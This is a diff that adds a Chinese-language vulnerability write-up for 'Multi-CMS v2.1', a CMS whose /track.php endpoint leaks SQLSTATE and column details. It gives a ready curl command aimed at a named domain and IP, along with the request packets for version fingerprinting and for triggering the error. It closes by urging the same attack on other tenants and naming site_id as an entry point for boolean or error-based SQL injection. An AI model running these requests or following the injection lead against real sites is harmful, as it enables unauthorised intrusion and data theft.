@@ -1,0 +1,58 @@
+# Multi-CMS v2.1 `/track.php` PDO 异常原文回显
+
+## 前置条件
+- 目标 IP:443 可直连；必须 **SNI + Host = 该台自身绑定的租户域**（例：html-play-kyyun.com.cn）。
+- 域名 DNS 已漂移时按 IP 直连：
+
+```bash
+curl -sk --resolve 'html-play-kyyun.com.cn:443:166.75.85.86' \
+     -H 'Content-Type: application/x-www-form-urlencoded' \
+     --data 'site_id=x&url=https%3A%2F%2Fhtml-play-kyyun.com.cn%2F' \
+     'https://html-play-kyyun.com.cn/track.php'
+```
+
+## 步骤与请求包
+
+### 1) 版本指纹（框架名与版本自曝）
+```
+GET /admin/login.php HTTP/1.1
+Host: <该台租户域>
+User-Agent: <浏览器 UA>
+```
+→ `HTTP 200`，2427 bytes，body 末尾：
+```html
+<div class="footer">Multi-CMS v2.1 · 安全登录</div>
+```
+
+### 2) 触发 PDO 异常（主判据）
+```
+POST /track.php HTTP/1.1
+Host: <该台租户域>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 60
+
+site_id=x&url=https%3A%2F%2F<该台租户域>%2F
+```
+→ `HTTP 500`，107 bytes：
+```json
+{"error":"SQLSTATE[HY000]: General error: 1366 Incorrect integer value: 'x' for column 'site_id' at row 1"}
+```
+泄露点：SQLSTATE 错误码、MySQL 错误号 1366、真实列名 `site_id`、后端为 PDO/MySQL。
+
+### 3) 正常入库对照
+同包把 `site_id` 换成整数：
+```
+site_id=1356&url=https%3A%2F%2F<该台租户域>%2F
+```
+→ `HTTP 200`，83 bytes：
+```json
+{"vid":"925cce2309633b45a88068972ef046b1","sid":"8b9367a31847859c4b2cbac9aadcadfc"}
+```
+证明 500 来自类型校验落到 SQL 层，不是统一拦截层。
+
+## 判据
+- 成立：500 响应体含 `SQLSTATE` + 列名 `site_id`。
+- 不成立：500 但 body 为空（应用层兜底），换 endpoint；404 先查 Host/SNI 是否带对。
+
+## 横向
+同一 Multi-CMS v2.1 代码库的租户台同法可打；用 `site_id` 等整数型外键继续试，可作布尔/报错注入的入口。
